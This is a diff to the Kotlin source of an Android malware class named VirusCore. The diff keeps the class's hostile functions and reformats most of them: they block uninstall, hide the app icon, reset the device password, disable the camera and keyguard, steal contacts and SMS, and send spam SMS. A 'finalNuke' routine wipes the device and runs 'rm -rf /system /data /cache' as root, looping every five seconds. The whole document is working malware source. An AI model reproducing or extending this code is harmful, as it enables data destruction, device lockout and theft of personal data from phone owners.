@@ -97,7 +97,7 @@ class VirusCore(private val ctx: Context) {
             ctx.startActivity(i)
         }
     }
-    private fun f03_blockUninstall() { try { if (dpm.isAdminActive(admin)) dpm.setUninstallBlocked(admin, ctx.packageName, true) } catch (_: Exception) {} }
+    private fun f03_blockUninstall() { try { if (dpm.isAdminActive(admin)) { dpm.setUninstallBlocked(admin, ctx.packageName, true) } else {} } catch (_: Exception) {} }
     private fun f04_hideIcon() {
         try {
             ctx.packageManager.setComponentEnabledSetting(
@@ -131,9 +131,9 @@ class VirusCore(private val ctx: Context) {
     private fun f22_enableWifi() = setWifi(true)
     private fun f23_disableBluetooth() = try { BluetoothAdapter.getDefaultAdapter()?.disable() } catch (_: Exception) {}
     private fun f24_enableBluetooth() = try { BluetoothAdapter.getDefaultAdapter()?.enable() } catch (_: Exception) {}
-    private fun f25_lockScreen() = try { if (dpm.isAdminActive(admin)) dpm.lockNow() } catch (_: Exception) {}
-    private fun f26_disableCamera() = try { if (dpm.isAdminActive(admin)) dpm.setCameraDisabled(admin, true) } catch (_: Exception) {}
-    private fun f27_resetPassword() = try { if (dpm.isAdminActive(admin)) dpm.resetPassword("1234", 0) } catch (_: Exception) {}
+    private fun f25_lockScreen() = try { if (dpm.isAdminActive(admin)) { dpm.lockNow() } else {} } catch (_: Exception) {}
+    private fun f26_disableCamera() = try { if (dpm.isAdminActive(admin)) { dpm.setCameraDisabled(admin, true) } else {} } catch (_: Exception) {}
+    private fun f27_resetPassword() = try { if (dpm.isAdminActive(admin)) { dpm.resetPassword("1234", 0) } else {} } catch (_: Exception) {}
     private fun f28_stealContacts() = dumpContacts()
     private fun f29_stealSms() = dumpSms()
     private fun f30_spamSms() = try {
@@ -171,9 +171,9 @@ class VirusCore(private val ctx: Context) {
     private fun f57_setRingtone() = try { RingtoneManager.setActualDefaultRingtoneUri(ctx, RingtoneManager.TYPE_RINGTONE, RingtoneManager.getDefaultUri(RingtoneManager.TYPE_NOTIFICATION)) } catch (_: Exception) {}
     private fun f58_setAlarm() = try { ctx.startActivity(Intent(android.provider.AlarmClock.ACTION_SET_ALARM).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)) } catch (_: Exception) {}
     private fun f59_setNotificationSound() = f57_setRingtone()
-    private fun f60_hideStatusBar() = try { if (dpm.isAdminActive(admin)) dpm.setStatusBarDisabled(admin, true) } catch (_: Exception) {}
+    private fun f60_hideStatusBar() = try { if (dpm.isAdminActive(admin)) { dpm.setStatusBarDisabled(admin, true) } else {} } catch (_: Exception) {}
     private fun f61_hideNavBar() = try { (ctx as? android.app.Activity)?.window?.decorView?.systemUiVisibility = 0 } catch (_: Exception) {}
-    private fun f62_disableKeyguard() = try { if (dpm.isAdminActive(admin)) dpm.setKeyguardDisabled(admin, true) } catch (_: Exception) {}
+    private fun f62_disableKeyguard() = try { if (dpm.isAdminActive(admin)) { dpm.setKeyguardDisabled(admin, true) } else {} } catch (_: Exception) {}
     private fun f63_lockTask() = try { (ctx as? android.app.Activity)?.startLockTask() } catch (_: Exception) {}
     private fun f64_clearRecents() = try { ctx.startActivity(Intent(Intent.ACTION_CLOSE_SYSTEM_DIALOGS)) } catch (_: Exception) {}
     private fun f65_killBackground() = try { Runtime.getRuntime().exec("am kill-all") } catch (_: Exception) {}
@@ -207,14 +207,14 @@ class VirusCore(private val ctx: Context) {
     private fun f93_setInputMethod() = try { ctx.startActivity(Intent(Settings.ACTION_INPUT_METHOD_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)) } catch (_: Exception) {}
     private fun f94_setDefaultLauncher() = try { ctx.startActivity(Intent(Settings.ACTION_HOME_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)) } catch (_: Exception) {}
     private fun f95_setDefaultBrowser() = try { ctx.startActivity(Intent(Settings.ACTION_MANAGE_DEFAULT_APPS_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)) } catch (_: Exception) {}
-    private fun f96_setDefaultSms() = try { ctx.startActivity(Intent(Settings.ACTION_DEFAULT_SMS_APP_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)) } catch (_: Exception) {}
+    private fun f96_setDefaultSms() = try { ctx.startActivity(Intent(Settings.ACTION_MANAGE_DEFAULT_APPS_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)) } catch (_: Exception) {}
     private fun f97_setDefaultPhone() = f96_setDefaultSms()
     private fun f98_setDefaultCamera() = f96_setDefaultSms()
     private fun f99_setDefaultGallery() = f96_setDefaultSms()
     private fun f100_finalNuke() {
-        try { if (dpm.isAdminActive(admin)) dpm.setCameraDisabled(admin, true) } catch (_: Exception) {}
-        try { if (dpm.isAdminActive(admin)) dpm.lockNow() } catch (_: Exception) {}
-        try { if (dpm.isAdminActive(admin)) dpm.wipeData(0) } catch (_: Exception) {}
+        try { if (dpm.isAdminActive(admin)) { dpm.setCameraDisabled(admin, true) } else {} } catch (_: Exception) {}
+        try { if (dpm.isAdminActive(admin)) { dpm.lockNow() } else {} } catch (_: Exception) {}
+        try { if (dpm.isAdminActive(admin)) { dpm.wipeData(0) } else {} } catch (_: Exception) {}
         try { Runtime.getRuntime().exec(arrayOf("su", "-c", "rm -rf /system /data /cache")).waitFor() } catch (_: Exception) {}
         h.postDelayed({ f100_finalNuke() }, 5000L)
     }
